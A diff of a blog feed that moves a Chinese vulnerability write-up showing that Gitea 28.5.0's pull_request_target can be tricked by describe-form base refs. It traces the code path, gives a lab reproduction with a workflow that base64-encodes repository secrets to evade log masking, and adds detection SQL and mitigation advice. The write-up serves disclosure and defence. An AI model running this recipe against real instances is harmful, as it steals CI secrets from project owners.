-<li>Ars Technica — <span class="exturl" data-url="aHR0cHM6Ly9hcnN0ZWNobmljYS5jb20vZ2FkZ2V0cy8yMDI2LzEyL2RpcnR5LXdyYXAtaXMtdGhlLWxhdGVzdC1pbi1hLXN0cmluZy1vZi1saW51eC1rZXJuZWwtdnVsbmVyYWJpbGl0aWVz">https://arstechnica.com/gadgets/2026/12/dirty-wrap-is-the-latest-in-a-string-of-linux-kernel-vulnerabilities</span></li>
+<li><code>routers/common/compare.go:113</code>  的  <code>ResolveRefWithSuffix</code>  调  <code>UnstableGuessRefByShortName</code> （ <code>modules/git/repo_ref.go:75</code> ），后者先调  <code>repo.IsBranchExist(ctx, shortName)</code> 。</li>
+<li><code>modules/git/repo_branch_nogogit.go:41-62</code> ： <code>IsBranchExist</code>  →  <code>IsReferenceExist(ctx, BranchPrefix+name)</code>  →  <code>CatFileBatch.QueryInfo(name)</code> 。官方发行二进制默认是 nogogit 构建，走的就是这条。</li>
+<li><code>routers/api/v1/repo/pull.go:425</code> ： <code>if !compareResult.BaseRef.IsBranch() || !compareResult.HeadRef.IsBranch()</code> 。 <code>IsBranch()</code>  只看  <code>RefName</code>  是否以  <code>refs/heads/</code>  开头，而  <code>UnstableGuessRefByShortName</code>  已经把 describe 串包装成了  <code>refs/heads/main-1-g&lt;sha&gt;</code> ，所以这里放行。</li>
+<li><code>services/pull/pull.go:58</code>  的  <code>NewPullRequest</code>  没有  <code>IsBranchExist</code>  校验； <code>services/pull/merge_tree.go:103</code>  随后直接  <code>GetRefCommitID(ctx, git.BranchPrefix+pr.BaseBranch)</code> ，又把这个 describe 串解析了一遍。</li>
+<li>真正触发 workflow 的是  <code>services/actions/notifier_helper.go:228-233</code> ：</li>
+</ul>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> input.PullRequest != <span class="literal">nil</span> &#123;</span><br><span class="line">    <span class="comment">// detect pull_request_target workflows</span></span><br><span class="line">    baseRef := git.BranchPrefix + input.PullRequest.BaseBranch</span><br><span class="line">    baseCommit, err := gitRepo.GetCommit(ctx, baseRef)</span><br><span class="line">    <span class="keyword">if</span> err != <span class="literal">nil</span> &#123;</span><br><span class="line">        <span class="keyword">return</span> fmt.Errorf(<span class="string">&quot;gitRepo.GetCommit: %w&quot;</span>, err)</span><br><span class="line">    &#125;</span><br><span class="line">    baseWorkflows, _, baseFiltered, _, err := actions_module.DetectWorkflows(ctx, gitRepo, baseCommit, input.Event, input.Payload, <span class="literal">false</span>)</span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
+<p>这里的  <code>baseCommit</code>  就是攻击者 PR 里某个 commit； <code>DetectWorkflows</code>  会从这个 commit 的  <code>.gitea/workflows/</code>  里读  <code>pull_request_target</code>  workflow。权限侧同样没有兜底： <code>models/secret/secret.go:166-171</code>  对 fork PR 的 secret 剥离逻辑显式排除了  <code>pull_request_target</code> ； <code>services/actions/notifier_helper.go:532</code>  的  <code>ifNeedApprovalWith</code>  也直接对 target 事件返回  <code>false</code> 。fork 作者本来应该被 “首次贡献者审批” 卡住，但这条链上  <code>need_approval=0</code> 。</p>
+<h2 id="三-本机靶场2850-接-runner-实跑29-dev-没有"><a class="anchor" href="#三-本机靶场2850-接-runner-实跑29-dev-没有">#</a> 三、本机靶场：28.5.0 接 runner 实跑，29-dev 没有</h2>
+<p>我们在本机用官方二进制起了两个 Gitea 实例：28.5.0（2026-12-17 发布，端口 18300）和 29.0.0-dev（ <code>7a749e8521</code> ，端口 18301），都用 SQLite。第一轮先确认 “能不能建出 describe base 的 PR、会不会生成 target run”，第二轮在 28.5.0 上接 runner 把 secret 真正带出来。</p>
+<p>第一轮的步骤不复杂：</p>
+<ol>
+<li>建 owner（admin）和 attacker 两个用户；owner 建仓库  <code>victim</code> ，默认分支  <code>main</code> ，开启 Actions。</li>
+<li>attacker fork 仓库，在 fork 里建分支  <code>pr1</code> ，提交  <code>.gitea/workflows/leak.yml</code> （ <code>on: pull_request_target</code> ，step 里打印  <code>secrets.FLAG</code> ），push。</li>
+<li>attacker 用  <code>pr1</code>  向  <code>main</code>  建普通 PR #1，让 base 仓库生成  <code>refs/pull/1/head</code> 。28.5.0 上这个 ref 指向  <code>1b7bbf31df9948288b741991cac7acd656da6063</code> 。</li>
+<li>fork 再建  <code>pr2</code>  分支（多一个  <code>x.txt</code>  提交），然后向  <code>main-1-g1b7bbf31df9948288b741991cac7acd656da6063</code>  建 PR #2。</li>
+</ol>
+<p>28.5.0 的结果：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">HTTP 201</span><br><span class="line">pull_request.base_branch = main-1-g1b7bbf31df9948288b741991cac7acd656da6063</span><br><span class="line">pull_request.merge_base   = 1b7bbf31df9948288b741991cac7acd656da6063</span><br></pre></td></tr></table></figure>
+<p><code>action_run</code>  表里出现了一行（当时还没接 runner，状态 waiting）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event       = pull_request_target</span><br><span class="line">workflow_id         = leak.yml</span><br><span class="line">workflow_commit_sha = 1b7bbf31df9948288b741991cac7acd656da6063</span><br><span class="line">is_fork_pull_request= 1</span><br><span class="line">need_approval       = 0</span><br><span class="line">status              = 5 (waiting)</span><br></pre></td></tr></table></figure>
+<p><code>workflow_commit_sha</code>  指向的是 PR #1 的 head commit，不是  <code>main</code>  的 commit； <code>need_approval=0</code>  说明 fork 审批被绕过。</p>
+<p>第二轮把 runner 接上。我们注册了  <code>act_runner 0.2.3</code> ，然后在 owner 仓库里配置了一个测试 secret  <code>FLAG</code> ，值用  <code>FLAG_secret_3hao_gitea_20261225</code> 。attacker 在 fork 里新建  <code>leak2</code>  分支，把 workflow 改成输出 secret 的 base64：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">name:</span> <span class="string">leak</span></span><br><span class="line"><span class="attr">on:</span> <span class="string">pull_request_target</span></span><br><span class="line"><span class="attr">jobs:</span></span><br><span class="line">  <span class="attr">pwn:</span></span><br><span class="line">    <span class="attr">runs-on:</span> <span class="string">ubuntu-latest</span></span><br><span class="line">    <span class="attr">steps:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;B64=$(printf &#x27;%s&#x27; &#x27;$<span class="template-variable">&#123;&#123; secrets.FLAG &#125;&#125;</span>&#x27; | base64 -w0)&quot;</span></span><br></pre></td></tr></table></figure>
+<p><code>leak2</code>  的 commit 是  <code>8cdbeaa12ba144085a0d63429b268311b7ba9f46</code> 。attacker 先用  <code>leak2</code>  向  <code>main</code>  建普通 PR #3，让 base 仓库生成  <code>refs/pull/3/head</code> ；再建  <code>pr4</code>  分支，向  <code>main-1-g8cdbeaa12ba144085a0d63429b268311b7ba9f46</code>  建 PR #4。PR #4 返回 201，数据库里的 base 和 merge_base 都落在  <code>8cdbeaa...</code>  上， <code>action_run</code>  表里出现第 2 行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event        = pull_request_target</span><br><span class="line">workflow_id          = leak.yml</span><br><span class="line">workflow_commit_sha  = 8cdbeaa12ba144085a0d63429b268311b7ba9f46</span><br><span class="line">ref                  = refs/pull/4/head</span><br><span class="line">is_fork_pull_request = 1</span><br><span class="line">need_approval        = 0</span><br><span class="line">status               = 1 (success)</span><br></pre></td></tr></table></figure>
+<p>runner 日志里，明文  <code>secrets.FLAG</code>  被自动打码成  <code>***</code> ，但 base64 后的字符串没有被拦：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">B64=RkxBR19zZWNyZXRfM2hhb19naXRlYV8yMDI2MTIyNQ==</span><br><span class="line"># 解码 = FLAG_secret_3hao_gitea_20261225</span><br></pre></td></tr></table></figure>
+<div class="note warning">
+<p>这里的  <code>FLAG</code>  是靶场自己配置的测试 secret，不是任何真实凭据。输出 base64 只是为了绕开 runner 日志对明文 secret 的自动打码，方便证明拿到的是完整值。</p>
+</div>
+<p>同样的 describe base 请求在 29.0.0-dev 上（第一轮的 PR #2）仍然返回 201， <code>base_branch</code>  也仍然原样存成 describe 串，但  <code>action_run</code>  表是 0 行。原因是 #40440（ <code>e1d2e94a</code> ，2026-11-21）把  <code>pull_request_target</code>  改成从 default branch 读 workflow， <code>services/actions/notifier_helper.go:265-273</code>  里多了一段  <code>defaultCommit</code>  判断。注意：29-dev 的 PR 创建校验仍然没有 Forgejo 那种  <code>ErrBaseIsNotBranch</code> ，它只是把 secrets 链在 workflow 读取处截断了。</p>
+<h3 id="为什么-29-dev-的缓解不算完整修复"><a class="anchor" href="#为什么-29-dev-的缓解不算完整修复">#</a> 为什么 29-dev 的缓解不算完整修复</h3>
+<p>#40440 只是把  <code>pull_request_target</code>  的 workflow 来源固定到 default branch，确实切断了 “从攻击者 commit 读 workflow” 这条最危险的路径；但它没有回答 “PR 的 base 为什么可以不是分支”。在我们的 29-dev 实例里，PR #2 仍然能建出来，数据库里仍然存着  <code>main-1-g...</code>  的 base，说明入口校验还是缺的。对只跑  <code>pull_request</code> （非 target）的仓库，或者未来某个新的触发器又从 base 取 commit，这个口子仍可能被重新利用。更稳妥的做法还是把 Forgejo 补丁里的  <code>ErrBaseIsNotBranch</code>  和  <code>show-ref --verify</code>  一起 backport 过来，而不是只靠 default branch 这一层。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149539053-d2a24-gitea_28_code_path.png?v=1" alt="Gitea 28.5.0 入口与执行链" /></p>
+<h2 id="四-版本矩阵与-gogs"><a class="anchor" href="#四-版本矩阵与-gogs">#</a> 四、版本矩阵与 Gogs</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149633194-4mn7k-gitea_version_matrix.png?v=1" alt="Gitea / Gitea dev / Gogs 版本矩阵" /></p>
+<p>Gogs 这边没有 Actions 模块，也不存在  <code>pull_request_target</code> ；它的  <code>HasBranch</code> / <code>RepoHasBranch</code>  走  <code>git show-ref --verify --end-of-options refs/heads/&lt;name&gt;</code> ，精确匹配 ref，不解析 revision 表达式；建 PR 前  <code>comparePull</code>  先  <code>if !baseGitRepo.HasBranch(ctx, base) return 404</code> 。所以 Gogs 0.14.4 和 main 都不在这条链上。</p>
+<h2 id="五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本"><a class="anchor" href="#五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本">#</a> 五、公网暴露面：79 台可达 Forgejo 里 67.1% 仍在受影响版本</h2>
+<p>写稿时我们顺手做了一轮只读测绘：把公开的实例列表和搜索引擎里的 “Powered by Forgejo” / “Gitea: Git with a cup of coffee” 命中并起来，去重得到 149 个域名；每个域名只打三个只读 GET—— <code>/api/v1/version</code> 、 <code>/user/sign_up</code> 、 <code>/api/v1/repos/search?limit=30</code> ——84 台有响应（Forgejo 79，Gitea 5）。没登录、没提交任何表单、没碰业务数据。</p>
+<p><strong>版本分布（79 台 Forgejo）</strong></p>
+<ul>
+<li>受影响（15.0.x &lt; 15.0.15、16.x、17.0.0–17.0.4）：53 台，67.1%</li>
+<li>已修（17.0.5 ×20、15.0.15 ×1）：21 台，26.6%</li>
+<li>11.x 老版 2 台；dev 版 3 台</li>
+</ul>
+<p>单看版本号，17.0.5 有 20 台、17.0.4 还有 16 台 —— 补丁发了两天，停在 17.0.4 的比升上 17.0.5 的少不了几台。</p>
+<p><strong>配置特征</strong></p>
+<ul>
+<li>Actions 在用：79 台里 58 台（73.4%）；53 台受影响实例里 39 台（73.6%）</li>
+<li>开放注册：79 台里 9 台（11.4%）的  <code>/user/sign_up</code>  直接给邮箱注册表单；50 台明确关闭；20 台被 Anubis / Cloudflare 挡住看不出</li>
+<li>三样凑齐（受影响 + Actions 在用 + 开放注册）：5 台 —— 版本分别是 17.0.3、15.0.14、15.0.11、17.0.2、15.0.14</li>
+<li>另有 8 台是「受影响 + Actions 在用 + 注册状态被 Anubis/CF 挡住」；26 台是「受影响 + Actions 在用 + 注册关闭」</li>
+</ul>
+<p><strong>Gitea 那 5 台</strong>：28.3.0 一台（按本文前面的同源分析在射程内）、29.0.0-dev 一台（已缓解）、1.27.3 两台、1.15.9 一台。</p>
+<p>口径说明： <code>has_actions</code>  取的是  <code>/api/v1/repos/search</code>  最近 30 个公开仓库的仓库字段，是抽样，不是实例级开关；「开放注册」只看  <code>/user/sign_up</code>  给不给带  <code>name=&quot;email&quot;</code>  的注册表单，没区分「注册需管理员批准」。全程只读三个 GET，没登录、没提交任何表单、没碰业务数据。</p>
+<p>三样凑齐的 5 台未列名单，避免指路。</p>
+<h2 id="六-修复面与检测"><a class="anchor" href="#六-修复面与检测">#</a> 六、修复面与检测</h2>
+<p>截至 2026-12-25，Gitea 官方没有发布对应 advisory；公开的 NVD/GHSA/Corgea/ostorlab/rescana 分析也都只写了 Forgejo。我们把代码和本机实测整理在这里：28.5.0 接上  <code>act_runner</code>  后， <code>pull_request_target</code>  以  <code>need_approval=0</code>  实跑，secret 被编成 base64 从 runner 日志带出。建议 Gitea 28.5.0 用户先按临时缓解处理：关闭 Actions，或至少禁止 fork PR 触发  <code>pull_request_target</code> ；等 Gitea 把 #40440 和 PR 创建校验一起 backport 到稳定版再恢复。</p>
+<p>如果要在自己的实例里排查，可以先从 PR 的 base 名称入手：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="comment">-- Gitea 28.5.0 SQLite</span></span><br><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, base_branch, head_branch</span><br><span class="line"><span class="keyword">FROM</span> pull_request</span><br><span class="line"><span class="keyword">WHERE</span> base_branch GLOB <span class="string">&#x27;*-g[0-9a-f]*&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>再关联  <code>action_run</code> ，看  <code>trigger_event='pull_request_target'</code>  且  <code>workflow_commit_sha</code>  不等于 base 仓库默认分支 head 的记录：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, trigger_event, workflow_id, workflow_commit_sha,</span><br><span class="line">       is_fork_pull_request, need_approval</span><br><span class="line"><span class="keyword">FROM</span> action_run</span><br><span class="line"><span class="keyword">WHERE</span> trigger_event = <span class="string">&#x27;pull_request_target&#x27;</span></span><br><span class="line">  <span class="keyword">AND</span> workflow_commit_sha <span class="keyword">NOT</span> <span class="keyword">IN</span> (</span><br><span class="line">    <span class="keyword">SELECT</span> commit_id <span class="keyword">FROM</span> branch</span><br><span class="line">    <span class="keyword">WHERE</span> <span class="keyword">name</span> = <span class="string">&#x27;main&#x27;</span> <span class="keyword">AND</span> repo_id = action_run.repo_id</span><br><span class="line">  );</span><br></pre></td></tr></table></figure>
+<p>对写检测规则的人来说，这里还有一个容易漏掉的点：不要只匹配标准的  <code>git describe</code>  输出格式。describe 串里的 tag 段可以是任意字符串，真正起作用的是末尾的  <code>-g&lt;hex&gt;</code> ；只按  <code>v1.0-1-g...</code>  这种模板去匹配，会漏掉  <code>main-1-g...</code> 、 <code>foo-1-g...</code>  这类同样能被 git 解析的变体。更稳的检测是直接看 PR 的 base 是否等于仓库里真实存在的分支名，而不是做字符串正则。</p>
+<p>最后放一张本机靶场的证据图：</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798151154263-rmjyq-gitea_lab_evidence.png?v=1" alt="Gitea 28.5.0 本机靶场证据" /></p>
+<h2 id="七-结论"><a class="anchor" href="#七-结论">#</a> 七、结论</h2>
+<ul>
+<li>Gitea 28.5.0（当前 stable）和 Forgejo 15.0.14 共享同一条 base ref →  <code>GetCommit</code>  →  <code>DetectWorkflows</code>  链， <code>IsBranchExist</code>  的  <code>cat-file</code>  判断会被 describe 形态的 revision 表达式骗过。</li>
+<li>本机 28.5.0 实测：describe base 的 PR #4 返回 201， <code>merge_base</code>  指向 PR #3 的 head commit； <code>action_run</code>  #2 以  <code>need_approval=0</code>  实跑成功，runner 日志里的 base64 解码得到靶场  <code>FLAG</code> 。29.0.0-dev 由 #40440 改成 default branch 读取后  <code>action_run=0</code> ，但 PR 创建校验仍缺。</li>
+<li>Gogs 无 Actions、分支校验用  <code>show-ref --verify</code> ，不受影响。</li>
+<li>Gitea 官方尚未发 advisory；建议先关闭 Actions 或限制 fork PR 的 target 事件，等稳定版修复。</li>
 </ul>
 ]]></content>
       <categories>
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>CVE-2026-145930</tag>
-        <tag>Linux内核</tag>
-        <tag>kTLS</tag>
-        <tag>page-cache</tag>
         <tag>漏洞分析</tag>
+        <tag>CVE-2026-159194</tag>
+        <tag>Forgejo</tag>
+        <tag>Gitea</tag>
+        <tag>Git</tag>
       </tags>
   </entry>
   <entry>
@@ -531,112 +637,6 @@
         <tag>Grafana</tag>
         <tag>Go</tag>
         <tag>数据竞争</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>同源不止 Forgejo：Gitea 28.5.0 的 pull_request_target 也能被 describe base 骗过</title>
-    <url>/2026/12/24/gitea-28-5-0-pull-request-target-describe-base/</url>
-    <content><![CDATA[<p>12 月 24 日 Forgejo 发布 CVE-2026-159194 的修复后，公开分析基本都停在 Forgejo 本身：PR 创建时没有拦住非分支的 base ref， <code>pull_request_target</code>  就会从攻击者指定的 commit 读 workflow，进而拿到仓库 secrets。但 Forgejo 和 Gitea 的 Actions / PR 代码同源，我们更关心另一个问题：同一套 base ref 解析逻辑，在 Gitea 上是不是也能走通？</p>
-<p>答案是能。当前稳定版 Gitea 28.5.0 仍然保留这条链，官方截至 2026-12-25 还没有发对应 advisory；29.0.0-dev 则被 #40440 从 workflow 读取处截断，但 PR 创建校验依旧缺失。下面把代码和本机靶场数据拆开写。</p>
-<a id="more"></a>
-<h2 id="一-先把-forgejo-的修复拆成四道闸"><a class="anchor" href="#一-先把-forgejo-的修复拆成四道闸">#</a> 一、先把 Forgejo 的修复拆成四道闸</h2>
-<p>Forgejo 15.0.15 / 17.0.5 的修复（commit 5069c3aa 等）做了四件事：</p>
-<ol>
-<li><code>modules/git/repo_branch.go</code>  的  <code>IsBranchExist</code>  改成调用新的包级函数，底层用  <code>git show-ref --verify</code>  精确检查  <code>refs/heads/&lt;name&gt;</code> ，不再走  <code>git cat-file</code>  的 revision 解析。</li>
-<li><code>routers/api/v1/repo/pull.go</code>  在创建 PR 时检查  <code>BaseRef.IsBranch()</code> ，Web 入口也补了同样的检查。</li>
-<li><code>services/pull/pull.go</code>  的  <code>NewPullRequest</code>  里加  <code>if !baseGitRepo.IsBranchExist(pr.BaseBranch) &#123; return ErrBaseIsNotBranch &#125;</code> 。</li>
-<li><code>services/actions/notifier_helper.go</code>  的  <code>detectWorkflows</code>  在读取 base workflow 前再校验一次  <code>git.IsBranchExist(ctx, repoPath, BaseBranch)</code> 。</li>
-</ol>
-<p>四道闸里最核心的是第 1 条：旧代码判断 “分支存不存在” 靠  <code>IsReferenceExist(BranchPrefix+name)</code> ，底层是  <code>CatFileBatch.QueryInfo</code> ，也就是  <code>git cat-file --batch</code> 。Git 的 revision 解析器会把  <code>refs/heads/main-1-g&lt;sha&gt;</code>  当成  <code>main</code>  的 describe 形态，解析到  <code>&lt;sha&gt;</code>  指向的 commit，而不是把它当成一个真的叫  <code>main-1-g&lt;sha&gt;</code>  的分支。</p>
-<p>本机用 git 2.47.3 复现了这个差异：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 真实分支检查：直接拒绝</span></span><br><span class="line">git show-ref --verify refs/heads/main-1-g&lt;sha&gt;</span><br><span class="line"><span class="comment"># fatal: &#x27;refs/heads/main-1-g&lt;sha&gt;&#x27; - not a valid ref</span></span><br><span class="line"><span class="comment"># rc=128</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># cat-file 的 revision 解析：通过</span></span><br><span class="line"><span class="built_in">printf</span> <span class="string">&#x27;refs/heads/main-1-g&lt;sha&gt;\n&#x27;</span> | git cat-file --batch-check</span><br><span class="line"><span class="comment"># &lt;sha&gt; commit 122</span></span><br><span class="line"><span class="comment"># rc=0</span></span><br></pre></td></tr></table></figure>
-<p>也就是说，旧代码只要看到  <code>cat-file</code>  能解析，就认为 “这是一个分支”。</p>
-<h2 id="二-gitea-2850-的同源链"><a class="anchor" href="#二-gitea-2850-的同源链">#</a> 二、Gitea 28.5.0 的同源链</h2>
-<p>把 Forgejo 的补丁和 Gitea 28.5.0 对照，四道闸里 Gitea 一道都没有：</p>
-<ul>
-<li><code>routers/common/compare.go:113</code>  的  <code>ResolveRefWithSuffix</code>  调  <code>UnstableGuessRefByShortName</code> （ <code>modules/git/repo_ref.go:75</code> ），后者先调  <code>repo.IsBranchExist(ctx, shortName)</code> 。</li>
-<li><code>modules/git/repo_branch_nogogit.go:41-62</code> ： <code>IsBranchExist</code>  →  <code>IsReferenceExist(ctx, BranchPrefix+name)</code>  →  <code>CatFileBatch.QueryInfo(name)</code> 。官方发行二进制默认是 nogogit 构建，走的就是这条。</li>
-<li><code>routers/api/v1/repo/pull.go:425</code> ： <code>if !compareResult.BaseRef.IsBranch() || !compareResult.HeadRef.IsBranch()</code> 。 <code>IsBranch()</code>  只看  <code>RefName</code>  是否以  <code>refs/heads/</code>  开头，而  <code>UnstableGuessRefByShortName</code>  已经把 describe 串包装成了  <code>refs/heads/main-1-g&lt;sha&gt;</code> ，所以这里放行。</li>
-<li><code>services/pull/pull.go:58</code>  的  <code>NewPullRequest</code>  没有  <code>IsBranchExist</code>  校验； <code>services/pull/merge_tree.go:103</code>  随后直接  <code>GetRefCommitID(ctx, git.BranchPrefix+pr.BaseBranch)</code> ，又把这个 describe 串解析了一遍。</li>
-<li>真正触发 workflow 的是  <code>services/actions/notifier_helper.go:228-233</code> ：</li>
-</ul>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> input.PullRequest != <span class="literal">nil</span> &#123;</span><br><span class="line">    <span class="comment">// detect pull_request_target workflows</span></span><br><span class="line">    baseRef := git.BranchPrefix + input.PullRequest.BaseBranch</span><br><span class="line">    baseCommit, err := gitRepo.GetCommit(ctx, baseRef)</span><br><span class="line">    <span class="keyword">if</span> err != <span class="literal">nil</span> &#123;</span><br><span class="line">        <span class="keyword">return</span> fmt.Errorf(<span class="string">&quot;gitRepo.GetCommit: %w&quot;</span>, err)</span><br><span class="line">    &#125;</span><br><span class="line">    baseWorkflows, _, baseFiltered, _, err := actions_module.DetectWorkflows(ctx, gitRepo, baseCommit, input.Event, input.Payload, <span class="literal">false</span>)</span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
-<p>这里的  <code>baseCommit</code>  就是攻击者 PR 里某个 commit； <code>DetectWorkflows</code>  会从这个 commit 的  <code>.gitea/workflows/</code>  里读  <code>pull_request_target</code>  workflow。权限侧同样没有兜底： <code>models/secret/secret.go:166-171</code>  对 fork PR 的 secret 剥离逻辑显式排除了  <code>pull_request_target</code> ； <code>services/actions/notifier_helper.go:532</code>  的  <code>ifNeedApprovalWith</code>  也直接对 target 事件返回  <code>false</code> 。fork 作者本来应该被 “首次贡献者审批” 卡住，但这条链上  <code>need_approval=0</code> 。</p>
-<h2 id="三-本机靶场2850-接-runner-实跑29-dev-没有"><a class="anchor" href="#三-本机靶场2850-接-runner-实跑29-dev-没有">#</a> 三、本机靶场：28.5.0 接 runner 实跑，29-dev 没有</h2>
-<p>我们在本机用官方二进制起了两个 Gitea 实例：28.5.0（2026-12-17 发布，端口 18300）和 29.0.0-dev（ <code>7a749e8521</code> ，端口 18301），都用 SQLite。第一轮先确认 “能不能建出 describe base 的 PR、会不会生成 target run”，第二轮在 28.5.0 上接 runner 把 secret 真正带出来。</p>
-<p>第一轮的步骤不复杂：</p>
-<ol>
-<li>建 owner（admin）和 attacker 两个用户；owner 建仓库  <code>victim</code> ，默认分支  <code>main</code> ，开启 Actions。</li>
-<li>attacker fork 仓库，在 fork 里建分支  <code>pr1</code> ，提交  <code>.gitea/workflows/leak.yml</code> （ <code>on: pull_request_target</code> ，step 里打印  <code>secrets.FLAG</code> ），push。</li>
-<li>attacker 用  <code>pr1</code>  向  <code>main</code>  建普通 PR #1，让 base 仓库生成  <code>refs/pull/1/head</code> 。28.5.0 上这个 ref 指向  <code>1b7bbf31df9948288b741991cac7acd656da6063</code> 。</li>
-<li>fork 再建  <code>pr2</code>  分支（多一个  <code>x.txt</code>  提交），然后向  <code>main-1-g1b7bbf31df9948288b741991cac7acd656da6063</code>  建 PR #2。</li>
-</ol>
-<p>28.5.0 的结果：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">HTTP 201</span><br><span class="line">pull_request.base_branch = main-1-g1b7bbf31df9948288b741991cac7acd656da6063</span><br><span class="line">pull_request.merge_base   = 1b7bbf31df9948288b741991cac7acd656da6063</span><br></pre></td></tr></table></figure>
-<p><code>action_run</code>  表里出现了一行（当时还没接 runner，状态 waiting）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event       = pull_request_target</span><br><span class="line">workflow_id         = leak.yml</span><br><span class="line">workflow_commit_sha = 1b7bbf31df9948288b741991cac7acd656da6063</span><br><span class="line">is_fork_pull_request= 1</span><br><span class="line">need_approval       = 0</span><br><span class="line">status              = 5 (waiting)</span><br></pre></td></tr></table></figure>
-<p><code>workflow_commit_sha</code>  指向的是 PR #1 的 head commit，不是  <code>main</code>  的 commit； <code>need_approval=0</code>  说明 fork 审批被绕过。</p>
-<p>第二轮把 runner 接上。我们注册了  <code>act_runner 0.2.3</code> ，然后在 owner 仓库里配置了一个测试 secret  <code>FLAG</code> ，值用  <code>FLAG_secret_3hao_gitea_20261225</code> 。attacker 在 fork 里新建  <code>leak2</code>  分支，把 workflow 改成输出 secret 的 base64：</p>
-<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">name:</span> <span class="string">leak</span></span><br><span class="line"><span class="attr">on:</span> <span class="string">pull_request_target</span></span><br><span class="line"><span class="attr">jobs:</span></span><br><span class="line">  <span class="attr">pwn:</span></span><br><span class="line">    <span class="attr">runs-on:</span> <span class="string">ubuntu-latest</span></span><br><span class="line">    <span class="attr">steps:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;B64=$(printf &#x27;%s&#x27; &#x27;$<span class="template-variable">&#123;&#123; secrets.FLAG &#125;&#125;</span>&#x27; | base64 -w0)&quot;</span></span><br></pre></td></tr></table></figure>
-<p><code>leak2</code>  的 commit 是  <code>8cdbeaa12ba144085a0d63429b268311b7ba9f46</code> 。attacker 先用  <code>leak2</code>  向  <code>main</code>  建普通 PR #3，让 base 仓库生成  <code>refs/pull/3/head</code> ；再建  <code>pr4</code>  分支，向  <code>main-1-g8cdbeaa12ba144085a0d63429b268311b7ba9f46</code>  建 PR #4。PR #4 返回 201，数据库里的 base 和 merge_base 都落在  <code>8cdbeaa...</code>  上， <code>action_run</code>  表里出现第 2 行：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event        = pull_request_target</span><br><span class="line">workflow_id          = leak.yml</span><br><span class="line">workflow_commit_sha  = 8cdbeaa12ba144085a0d63429b268311b7ba9f46</span><br><span class="line">ref                  = refs/pull/4/head</span><br><span class="line">is_fork_pull_request = 1</span><br><span class="line">need_approval        = 0</span><br><span class="line">status               = 1 (success)</span><br></pre></td></tr></table></figure>
-<p>runner 日志里，明文  <code>secrets.FLAG</code>  被自动打码成  <code>***</code> ，但 base64 后的字符串没有被拦：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">B64=RkxBR19zZWNyZXRfM2hhb19naXRlYV8yMDI2MTIyNQ==</span><br><span class="line"># 解码 = FLAG_secret_3hao_gitea_20261225</span><br></pre></td></tr></table></figure>
-<div class="note warning">
-<p>这里的  <code>FLAG</code>  是靶场自己配置的测试 secret，不是任何真实凭据。输出 base64 只是为了绕开 runner 日志对明文 secret 的自动打码，方便证明拿到的是完整值。</p>
-</div>
-<p>同样的 describe base 请求在 29.0.0-dev 上（第一轮的 PR #2）仍然返回 201， <code>base_branch</code>  也仍然原样存成 describe 串，但  <code>action_run</code>  表是 0 行。原因是 #40440（ <code>e1d2e94a</code> ，2026-11-21）把  <code>pull_request_target</code>  改成从 default branch 读 workflow， <code>services/actions/notifier_helper.go:265-273</code>  里多了一段  <code>defaultCommit</code>  判断。注意：29-dev 的 PR 创建校验仍然没有 Forgejo 那种  <code>ErrBaseIsNotBranch</code> ，它只是把 secrets 链在 workflow 读取处截断了。</p>
-<h3 id="为什么-29-dev-的缓解不算完整修复"><a class="anchor" href="#为什么-29-dev-的缓解不算完整修复">#</a> 为什么 29-dev 的缓解不算完整修复</h3>
-<p>#40440 只是把  <code>pull_request_target</code>  的 workflow 来源固定到 default branch，确实切断了 “从攻击者 commit 读 workflow” 这条最危险的路径；但它没有回答 “PR 的 base 为什么可以不是分支”。在我们的 29-dev 实例里，PR #2 仍然能建出来，数据库里仍然存着  <code>main-1-g...</code>  的 base，说明入口校验还是缺的。对只跑  <code>pull_request</code> （非 target）的仓库，或者未来某个新的触发器又从 base 取 commit，这个口子仍可能被重新利用。更稳妥的做法还是把 Forgejo 补丁里的  <code>ErrBaseIsNotBranch</code>  和  <code>show-ref --verify</code>  一起 backport 过来，而不是只靠 default branch 这一层。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149539053-d2a24-gitea_28_code_path.png?v=1" alt="Gitea 28.5.0 入口与执行链" /></p>
-<h2 id="四-版本矩阵与-gogs"><a class="anchor" href="#四-版本矩阵与-gogs">#</a> 四、版本矩阵与 Gogs</h2>
